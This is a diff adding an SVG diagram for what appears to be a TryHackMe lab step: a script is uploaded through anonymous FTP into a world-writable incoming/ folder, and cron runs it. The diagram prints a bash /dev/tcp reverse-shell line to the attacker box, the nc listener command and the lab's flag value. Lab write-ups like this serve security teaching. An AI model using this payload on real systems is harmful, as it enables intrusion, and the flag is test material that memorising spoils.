@@ -1,0 +1,96 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1000 700" width="1000" height="700" role="img" aria-label="The AttackBox uploads a 55 byte script through anonymous FTP into incoming, cron runs it, and a reverse shell returns to the listener">
+<defs>
+<linearGradient id="bg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#0b0a1f"/><stop offset="1" stop-color="#1b1546"/></linearGradient>
+<pattern id="dots" width="26" height="26" patternUnits="userSpaceOnUse"><circle cx="2" cy="2" r="1.2" fill="#ffffff" fill-opacity="0.07"/></pattern>
+<pattern id="hatch" width="8" height="8" patternUnits="userSpaceOnUse" patternTransform="rotate(45)"><rect width="8" height="8" fill="#5d5890" fill-opacity="0.10"/><line x1="0" y1="0" x2="0" y2="8" stroke="#5d5890" stroke-width="3" stroke-opacity="0.45"/></pattern>
+<clipPath id="all"><rect width="1000" height="700" rx="18"/></clipPath>
+<marker id="mg" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#ff3f9e"/></marker>
+<marker id="lm" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#c8ff3a"/></marker>
+<marker id="cy" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#38d8ff"/></marker>
+<marker id="mu" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#a59fc9"/></marker>
+</defs>
+<g clip-path="url(#all)">
+<rect width="1000" height="700" fill="url(#bg)"/><rect width="1000" height="700" fill="url(#dots)"/>
+<text x="40.0" y="50.0" font-family="'Segoe UI','Helvetica Neue',Arial,sans-serif" font-size="21" font-weight="800" fill="#efeaff" fill-opacity="1" text-anchor="start">HOP 1: THE FTP DROP BOX AND THE CRON JOB THAT EMPTIES IT</text>
+<text x="40.0" y="76.0" font-family="'Segoe UI','Helvetica Neue',Arial,sans-serif" font-size="14.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">anonymous FTP may write into incoming/, and a cron job runs every file it finds there</text>
+<rect x="40.0" y="100.0" width="290.0" height="270.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#38d8ff" stroke-width="1.6" /><rect x="40.0" y="100.0" width="290.0" height="270.0" rx="12" fill="#38d8ff" fill-opacity="0.06" />
+<text x="56.0" y="124.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="start">ATTACKBOX  10.128.116.8</text>
+<text x="56.0" y="148.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start"># cat &gt; /tmp/recon_shell.sh &lt;&lt; 'EOF'</text>
+<text x="56.0" y="167.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="start">#!/bin/bash</text>
+<text x="56.0" y="186.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="start">bash -i &gt;&amp; /dev/tcp/10.128.116.8/4444 0&gt;&amp;1</text>
+<text x="56.0" y="205.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">EOF</text>
+<text x="56.0" y="224.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start"># ftp 10.128.178.18</text>
+<text x="56.0" y="243.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">Name: anonymous</text>
+<text x="56.0" y="262.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">230 Login successful.</text>
+<text x="56.0" y="281.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">ftp&gt; cd incoming</text>
+<text x="56.0" y="300.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">ftp&gt; put /tmp/recon_shell.sh recon_shell.sh</text>
+<text x="56.0" y="319.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">226 Transfer complete.</text>
+<text x="56.0" y="338.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.2" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">55 bytes sent</text>
+<rect x="385.0" y="100.0" width="230.0" height="270.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#ffc23a" stroke-width="1.6" /><rect x="385.0" y="100.0" width="230.0" height="270.0" rx="12" fill="#ffc23a" fill-opacity="0.06" />
+<text x="401.0" y="124.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#ffc23a" fill-opacity="1" text-anchor="start">TARGET  10.128.178.18</text>
+<text x="401.0" y="150.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">vsftpd 3.0.5</text>
+<text x="401.0" y="170.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">anonymous login allowed (230)</text>
+<rect x="405.0" y="214.0" width="190.0" height="20.0" rx="6" fill="#05040f" fill-opacity="1" stroke="#a59fc9" stroke-width="1.4" />
+<rect x="447.0" y="192.0" width="70.0" height="44.0" rx="4" fill="#efeaff" fill-opacity="0.92" />
+<text x="482.0" y="210.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#0b0a1f" fill-opacity="1" text-anchor="middle">55 B</text>
+<text x="482.0" y="226.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="8.5" font-weight="normal" fill="#0b0a1f" fill-opacity="1" text-anchor="middle">recon_shell.sh</text>
+<rect x="405.0" y="232.0" width="190.0" height="6.0" rx="3" fill="#05040f" fill-opacity="1" />
+<text x="500.0" y="262.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="16" font-weight="bold" fill="#ffc23a" fill-opacity="1" text-anchor="middle">incoming/</text>
+<text x="500.0" y="284.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="middle">drwxrwxrwx  115  123</text>
+<rect x="420.0" y="296.0" width="160.0" height="22.0" rx="11.0" fill="#ffc23a" fill-opacity="1" /><text x="500.0" y="310.8" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="bold" fill="#0b0a1f" fill-opacity="1" text-anchor="middle">[NSE: writeable]</text>
+<text x="500.0" y="346.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="middle">a drop box open to everyone</text>
+<rect x="670.0" y="100.0" width="290.0" height="270.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#c8ff3a" stroke-width="1.6" /><rect x="670.0" y="100.0" width="290.0" height="270.0" rx="12" fill="#c8ff3a" fill-opacity="0.06" />
+<text x="686.0" y="124.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">CRON ON THE TARGET</text>
+<circle cx="722.0" cy="178.0" r="34.0" fill="none" fill-opacity="1" stroke="#c8ff3a" stroke-width="2.4"/>
+<line x1="722.0" y1="150.0" x2="722.0" y2="146.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="736.0" y1="153.8" x2="738.0" y2="150.3" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="746.2" y1="164.0" x2="749.7" y2="162.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="750.0" y1="178.0" x2="754.0" y2="178.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="746.2" y1="192.0" x2="749.7" y2="194.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="736.0" y1="202.2" x2="738.0" y2="205.7" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="722.0" y1="206.0" x2="722.0" y2="210.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="708.0" y1="202.2" x2="706.0" y2="205.7" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="697.8" y1="192.0" x2="694.3" y2="194.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="694.0" y1="178.0" x2="690.0" y2="178.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="697.8" y1="164.0" x2="694.3" y2="162.0" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="708.0" y1="153.8" x2="706.0" y2="150.3" stroke="#c8ff3a" stroke-width="1.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="722.0" y1="178.0" x2="722.0" y2="156.0" stroke="#c8ff3a" stroke-width="2.6" stroke-opacity="1" stroke-linecap="round" />
+<line x1="722.0" y1="178.0" x2="740.0" y2="186.0" stroke="#c8ff3a" stroke-width="2.6" stroke-opacity="1" stroke-linecap="round" />
+<circle cx="722.0" cy="178.0" r="3.0" fill="#c8ff3a" fill-opacity="1"/>
+<text x="770.0" y="166.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12.5" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">runs every file</text>
+<text x="770.0" y="184.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12.5" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">found in incoming/</text>
+<text x="686.0" y="236.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.8" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">recon_user@tryhackme-2404:~$</text>
+<text x="686.0" y="256.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.8" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">cat ~/flag.txt</text>
+<text x="686.0" y="276.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.8" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">THM{5a3f1c92-7b4e-4d91-8c2a-</text>
+<text x="686.0" y="294.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.8" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">1f6e9b2a4c11}</text>
+<text x="686.0" y="336.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">the script runs with the rights</text>
+<text x="686.0" y="352.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">of the account that owns the cron job</text>
+<line x1="332.0" y1="220.0" x2="383.0" y2="220.0" stroke="#38d8ff" stroke-width="2.4" stroke-opacity="1" stroke-dasharray="6 5" stroke-linecap="round" marker-end="url(#cy)"/>
+<text x="357.0" y="208.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="middle">put</text>
+<line x1="617.0" y1="220.0" x2="668.0" y2="220.0" stroke="#c8ff3a" stroke-width="2.4" stroke-opacity="1" stroke-dasharray="6 5" stroke-linecap="round" marker-end="url(#lm)"/>
+<text x="642.0" y="208.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="middle">cron</text>
+<path d="M 815,372 C 815,418 185,418 185,372" fill="none" fill-opacity="1" stroke="#ff3f9e" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round" stroke-dasharray="8 6" marker-end="url(#mg)"><animate attributeName="stroke-dashoffset" from="0" to="-26" dur="1.4s" repeatCount="indefinite"/></path>
+<text x="500.0" y="434.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="middle">the script opens a reverse shell: listener on :4444 gets the connection</text>
+<text x="40.0" y="462.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">THE PAYLOAD, BYTE BY BYTE</text>
+<rect x="40.0" y="474.0" width="197.7" height="46.0" rx="8" fill="#38d8ff" fill-opacity="0.2" />
+<rect x="40.0" y="474.0" width="197.7" height="46.0" rx="8" fill="none" fill-opacity="1" stroke="#38d8ff" stroke-width="1.6" />
+<text x="138.9" y="495.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="middle">#!/bin/bash</text>
+<text x="138.9" y="512.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="middle">12 bytes</text>
+<rect x="240.7" y="474.0" width="719.3" height="46.0" rx="8" fill="#ff3f9e" fill-opacity="0.2" />
+<rect x="240.7" y="474.0" width="719.3" height="46.0" rx="8" fill="none" fill-opacity="1" stroke="#ff3f9e" stroke-width="1.6" />
+<text x="600.4" y="495.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="middle">bash -i &gt;&amp; /dev/tcp/10.128.116.8/4444 0&gt;&amp;1</text>
+<text x="600.4" y="512.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="middle">43 bytes, a reverse shell back to the AttackBox</text>
+<text x="500.0" y="546.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="middle">12 + 43 = 55 bytes: the same number vsftpd printed after the put</text>
+<rect x="40.0" y="572.0" width="294.0" height="50.0" rx="10" fill="#120f2e" fill-opacity="1" stroke="#5d5890" stroke-width="1.2" />
+<text x="54.0" y="592.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="start">listener</text>
+<text x="54.0" y="610.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">nc -lvnp 4444</text>
+<rect x="353.0" y="572.0" width="294.0" height="50.0" rx="10" fill="#120f2e" fill-opacity="1" stroke="#5d5890" stroke-width="1.2" />
+<text x="367.0" y="592.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="start">connection</text>
+<text x="367.0" y="610.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">from 10.128.178.18 port 38816</text>
+<rect x="666.0" y="572.0" width="294.0" height="50.0" rx="10" fill="#120f2e" fill-opacity="1" stroke="#5d5890" stroke-width="1.2" />
+<text x="680.0" y="592.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="start">prompt</text>
+<text x="680.0" y="610.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">recon_user@tryhackme-2404</text>
+<text x="40.0" y="652.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">the screenshot shows two puts (ports 60756 and 64435), both 55 bytes: the file was uploaded twice</text>
+<text x="40.0" y="674.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">bash: no job control in this shell: it is a raw reverse shell with no terminal, which matters again at the less hop</text>
+</g>
+</svg>
